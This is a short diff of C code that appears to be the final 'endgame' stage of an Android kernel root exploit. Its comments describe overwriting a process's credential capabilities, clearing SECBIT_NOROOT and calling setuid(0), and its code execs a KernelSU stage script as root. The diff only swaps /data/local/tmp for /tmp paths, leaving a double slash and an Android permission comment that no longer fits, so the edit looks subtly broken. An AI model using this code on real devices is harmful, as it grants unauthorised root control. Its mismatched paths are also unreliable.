@@ -5,7 +5,7 @@
  * The engine raises the live cred's capability masks, clears SECBIT_NOROOT and
  * sets the uids; setuid(0) then commits a fresh cred with cred == real_cred.
  * fork() gives the worker its own cred through copy_creds(), and that worker
- * execs /data/local/tmp/ksu_stage.sh, which prints the KSU_LOADED / KSU_STALE /
+ * execs /tmp//ksu_stage.sh, which prints the KSU_LOADED / KSU_STALE /
  * KSU_MISSING lines the app scans.  The parent parks instead of reaping it:
  * the app keeps reading this process's output while the script settles, and
  * the held zombie keeps the uid-0 task alive instead of letting the process
@@ -26,7 +26,7 @@
 
 void uar466_endgame(unsigned long cred, unsigned long slide)
 {
-    static const char kStage[] = "/data/local/tmp/ksu_stage.sh";
+    static const char kStage[] = "/tmp//ksu_stage.sh";
 
     fprintf(stderr, "[E] root: cred=%lx slide=%lx uid=%d euid=%d\n", cred,
             slide, (int)getuid(), (int)geteuid());
@@ -35,7 +35,7 @@ void uar466_endgame(unsigned long cred, unsigned long slide)
     /*
      * The capability write can leave low bits clear when the TCP per-cpu
      * reserve has a residual (e.g. CAP_DAC_OVERRIDE missing).  Root then
-     * cannot create a file in /data/local/tmp (0771 shell) or overwrite a
+     * cannot create a file in /tmp/ (0771 shell) or overwrite a
      * shell-owned 0755 stage script.  Replace the path as the launching
      * uid with a 0666 file first, so the root phase only has to open it.
      */
@@ -93,7 +93,7 @@ void uar466_endgame(unsigned long cred, unsigned long slide)
         {
             static char *const envp[] = {
                 (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
-                (char *)"HOME=/", (char *)"TMPDIR=/data/local/tmp",
+                (char *)"HOME=/", (char *)"TMPDIR=/tmp/",
                 (char *)"ANDROID_DATA=/data", (char *)"ANDROID_ROOT=/system",
                 NULL};
             char *const av[] = {(char *)"sh", (char *)kStage, NULL};
